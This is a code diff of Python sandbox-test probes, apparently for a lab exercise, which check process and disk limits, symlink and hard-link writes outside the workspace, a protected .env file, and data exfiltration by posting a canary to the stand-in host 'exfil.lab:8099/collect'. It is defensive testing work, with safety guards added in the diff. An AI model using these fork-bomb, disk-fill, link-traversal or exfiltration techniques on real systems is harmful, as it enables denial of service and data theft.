@@ -1,105 +1,126 @@
-"""Năm probe tấn công chính sandbox của bạn (phần 4). Chạy BÊN TRONG sandbox.
-
-Mỗi probe trả về "blocked" (control đã chặn) hoặc "LEAKED" (lọt). Mọi kết quả khác coi như lọt.
-Probe được thiết kế có giới hạn: không làm treo máy nếu lỡ chạy ngoài sandbox.
-"""
+"""Bounded Day24 probes. Use exclusively the synthetic lab fixtures."""
 import errno
 import os
 import subprocess
+import sys
+import tempfile
+import urllib.error
 import urllib.request
+from pathlib import Path
 
-# File mồi do lab/setup.sh tạo sẵn, nằm NGOÀI workspace. Không bao giờ trỏ vào file hệ thống thật.
-OUTSIDE = os.environ.get("D24_OUTSIDE", os.path.expanduser("~/d24_outside.txt"))
-WORKSPACE = os.environ.get("D24_WORKSPACE", os.path.abspath("workspace"))
-EXFIL_URL = os.environ.get("D24_EXFIL_URL", "http://exfil.lab:8099/collect")
+OUTSIDE = Path(os.environ.get('D24_OUTSIDE', str(Path.home() / 'd24_outside.txt')))
+WORKSPACE = Path(os.environ.get('D24_WORKSPACE', 'workspace')).resolve()
+EXFIL_URL = os.environ.get('D24_EXFIL_URL', 'http://exfil.lab:8099/collect')
+DENIED = {errno.EPERM, errno.EACCES, errno.EROFS}
 
 
-def fork_probe(n: int = 500) -> str:
-    """Kỳ vọng: giới hạn PIDs (vd. --pids-limit=128) chặn trước khi tạo đủ n process."""
+def detail(name, message):
+    print(f'{name}: {message}', file=sys.stderr)
+
+
+def failure(name, exc, allowed):
+    detail(name, repr(exc))
+    return 'blocked' if exc.errno in allowed else f'error: {exc}'
+
+
+def fork_probe(n=40):
     procs = []
     try:
         for _ in range(n):
-            procs.append(subprocess.Popen(["sleep", "5"]))
-        return "LEAKED"                                  # tạo đủ n process → không có giới hạn
-    except OSError:                                      # EAGAIN: Resource temporarily unavailable
-        return "blocked"
+            procs.append(subprocess.Popen(['sleep', '3']))
+        detail('fork_bomb', f'created {len(procs)} processes')
+        return 'LEAKED'
+    except OSError as exc:
+        return failure('fork_bomb', exc, {errno.EAGAIN})
     finally:
         for p in procs:
-            p.kill()
+            if p.poll() is None:
+                p.kill()
             p.wait()
 
 
-def _writable_path(candidates: list[str]) -> str | None:
-    """Thư mục đầu tiên thật sự ghi được. Không ghi được một chỗ thì kẻ tấn công ghi chỗ khác."""
-    for d in candidates:
-        probe = os.path.join(d, ".d24_write_test")
+def disk_probe(mb=80, path=None):
+    dirs = [Path(path or os.environ['D24_FILL_PATH'])] if path or 'D24_FILL_PATH' in os.environ else [Path('/tmp'), WORKSPACE]
+    for d in dirs:
         try:
-            with open(probe, "wb") as f:
-                f.write(b"x")
-            os.remove(probe)
-            return os.path.join(d, "d24_fill.bin")
-        except OSError:
+            f = tempfile.NamedTemporaryFile(prefix='d24-fill-', dir=d)
+        except OSError as exc:
+            detail('disk_fill_setup', repr(exc))
             continue
-    return None
+        with f:
+            try:
+                for _ in range(mb):
+                    f.write(b'x' * (1 << 20))
+                    f.flush()
+                detail('disk_fill', f'wrote {mb} MiB to {d}')
+                return 'LEAKED'
+            except OSError as exc:
+                return failure('disk_fill', exc, {errno.ENOSPC, errno.EDQUOT, errno.EFBIG})
+    return 'error: no writable test directory'
 
 
-def disk_probe(mb: int = 256, path: str | None = None) -> str:
-    """Kỳ vọng: tmpfs có size (vd. 64m) hoặc quota báo hết chỗ trước khi ghi đủ mb.
-
-    Probe này đo GIỚI HẠN DUNG LƯỢNG, không đo quyền ghi: nó ghi vào chỗ đầu tiên ghi được
-    (D24_FILL_PATH, /tmp, rồi workspace) và chỉ tính "blocked" khi gặp lỗi hết chỗ/quota.
-    Trước đây EPERM ở /tmp cũng tính là blocked — với srt trên macOS, /tmp không ghi được nên
-    probe báo blocked giả, trong khi workspace ghi thoải mái.
-
-    Lưu ý: sandbox-runtime (srt) KHÔNG giới hạn tài nguyên — chỉ chạy srt thì probe này và fork_probe
-    sẽ lọt. Đó là residual risk thật; giới hạn tài nguyên đến từ container/cgroup (sandbox/runner.py).
-    """
-    path = path or os.environ.get("D24_FILL_PATH") or _writable_path(["/tmp", WORKSPACE])
-    if path is None:
-        return "error: không tìm được chỗ nào ghi được để thử giới hạn dung lượng"
-    existed = os.path.exists(path)                       # chỉ dọn file do chính probe tạo ra
+def _write_through(name, make_link):
+    if OUTSIDE.name != 'd24_outside.txt' or not OUTSIDE.is_file() or OUTSIDE.is_symlink():
+        return 'error: missing or invalid dedicated outside fixture'
+    # Unique path; never unlink or overwrite a pre-existing file.
+    link = WORKSPACE / ('d24-' + name + '-' + os.urandom(6).hex())
+    made = False
     try:
-        with open(path, "wb") as f:
-            for _ in range(mb):
-                f.write(os.urandom(1 << 20))
-                f.flush()
-        return "LEAKED"
-    except OSError as e:
-        if e.errno in (errno.ENOSPC, errno.EDQUOT, errno.EFBIG):   # hết chỗ, hết quota, vượt ulimit -f
-            return "blocked"
-        return f"error: {e}"
+        make_link(OUTSIDE.resolve(), link)
+        made = True
+        # Test write-open only: no need to change the fixture to establish write access.
+        fd = os.open(link, os.O_WRONLY | os.O_APPEND)
+        os.close(fd)
+        detail(name, 'write-open succeeded through link')
+        return 'LEAKED'
+    except OSError as exc:
+        return failure(name, exc, DENIED)
     finally:
-        if not existed and os.path.isfile(path):
-            os.remove(path)
+        if made:
+            link.unlink(missing_ok=True)
 
 
-def _write_through(make_link, link: str) -> str:
+def symlink_probe():
+    return _write_through('symlink_traversal', os.symlink)
+
+
+def hardlink_probe():
+    return _write_through('hard_link', os.link)
+
+
+def exfil_probe(canary):
+    import re
+    from urllib.parse import urlparse
+    u = urlparse(EXFIL_URL)
+    if not re.fullmatch(r'LOGIX_CANARY_[0-9a-f]{16}', canary) or u.scheme != 'http' or u.hostname not in {'exfil.lab', '127.0.0.1'} or u.port != 8099 or u.path != '/collect':
+        return 'error: only the synthetic local lab listener is allowed'
     try:
-        make_link(OUTSIDE, link)
-        with open(link, "a") as f:
-            f.write("x")                                 # ghi xuyên link → chạm file ngoài workspace
-        return "LEAKED"
-    except OSError:
-        return "blocked"
-    finally:
-        if os.path.lexists(link):
-            os.remove(link)
+        with urllib.request.urlopen(EXFIL_URL, data=canary.encode(), timeout=3) as response:
+            detail('exfiltration', f'HTTP {response.status}')
+        return 'LEAKED'
+    except urllib.error.HTTPError as exc:
+        detail('exfiltration', repr(exc))
+        return 'blocked' if exc.code == 403 else f'error: HTTP {exc.code}'
+    except urllib.error.URLError as exc:
+        # A refused connection, DNS error or timeout alone is not evidence of enforcement.
+        reason = exc.reason
+        detail('exfiltration', repr(reason))
+        if isinstance(reason, OSError) and reason.errno in {errno.ENETUNREACH, errno.EHOSTUNREACH, errno.EACCES, errno.EPERM}:
+            return 'blocked'
+        return f'error: {reason}'
+    except OSError as exc:
+        return failure('exfiltration', exc, {errno.ENETUNREACH, errno.EHOSTUNREACH, errno.EACCES, errno.EPERM})
 
 
-def symlink_probe() -> str:
-    """Kỳ vọng: đích thật của symlink nằm ngoài vùng ghi → bị từ chối."""
-    return _write_through(os.symlink, os.path.join(WORKSPACE, "evil_symlink"))
-
-
-def hardlink_probe() -> str:
-    """sandbox-runtime tự nêu hard link là giới hạn đã biết: nếu lọt, ghi vào residual risk."""
-    return _write_through(os.link, os.path.join(WORKSPACE, "evil_hardlink"))
-
-
-def exfil_probe(canary: str) -> str:
-    """Kỳ vọng: egress proxy từ chối (exfil.lab không có trong allowlist). srt đặt sẵn HTTP(S)_PROXY."""
+def protected_env_probe():
+    """Probe 6: attempt write-open of the synthetic protected .env, without modifying bytes."""
+    fixture = WORKSPACE / '.env'
+    if not fixture.is_file() or fixture.is_symlink():
+        return 'error: missing or invalid fixture'
     try:
-        urllib.request.urlopen(EXFIL_URL, data=canary.encode(), timeout=3)
-        return "LEAKED"
-    except OSError:
-        return "blocked"
+        fd = os.open(fixture, os.O_WRONLY | os.O_APPEND | os.O_NOFOLLOW)
+        os.close(fd)
+        detail('protected_env_write', 'write-open succeeded; no bytes modified')
+        return 'LEAKED'
+    except OSError as exc:
+        return failure('protected_env_write', exc, DENIED)
